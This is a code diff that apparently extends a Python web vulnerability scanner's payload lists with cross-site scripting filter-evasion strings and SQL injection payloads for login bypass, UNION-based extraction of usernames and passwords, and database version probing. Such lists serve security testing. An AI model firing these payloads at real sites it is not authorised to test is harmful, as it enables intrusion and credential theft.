@@ -125,6 +125,17 @@ XSS_PAYLOADS = [
 ]
 
 XSS_PAYLOADS += [
+    # Curated from PayloadsAllTheThings (MIT): common evasion/polyglots.
+    "<scr<script>ipt>alert('XSS')</scr<script>ipt>",
+    '"><script>alert(String.fromCharCode(88,83,83))</script>',
+    "<script>\u0061lert('22')</script>",
+    "<img src=x onerror=alert('XSS')//",
+    "<img src=x oneonerrorrror=alert(1)>",
+    "<img src=x:alert(alt) onerror=eval(src) alt=xss>",
+    "<svg onload=alert(1)//",
+    '<iframe srcdoc="<script>alert(1)</script>">',
+    '<object data="javascript:alert(1)">',
+    '<a href="javascript:alert(1)">x</a>',
     '"><svg/onload=alert(1)>',
     "'><svg/onload=alert(1)>",
     '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>',
@@ -286,6 +297,15 @@ def test_sqli_boolean(url: str, session: requests.Session, param: Dict):
 
 
 SQLI_PAYLOADS += [
+    # Curated from PayloadsAllTheThings (MIT): auth bypass / UNION / error.
+    ("admin'--", "auth_admin_dash"),
+    ("admin' AND 1=0 UNION ALL SELECT 'admin', '161ebd7d45089b3446ee4e0d86dbcf92'--", "auth_md5_union"),
+    ("1' UNION SELECT username, password FROM users --", "union_users"),
+    ("' AND 1=0 UNION ALL SELECT NULL,NULL--", "union_all_null"),
+    ("1' ORDER BY 1-- -", "order_by_1"),
+    ("1' ORDER BY 100-- -", "order_by_100"),
+    ("' AND @@version--", "mysql_version"),
+    ("' AND 1=CAST((SELECT version()) AS numeric)--", "pg_version_cast"),
     ("' OR SLEEP(5)-- -", "mysql_sleep_dash"),
     ("'; SELECT pg_sleep(5)--", "pg_sleep_dash"),
     ("' AND 1=CONVERT(int,@@version)--", "mssql_convert"),
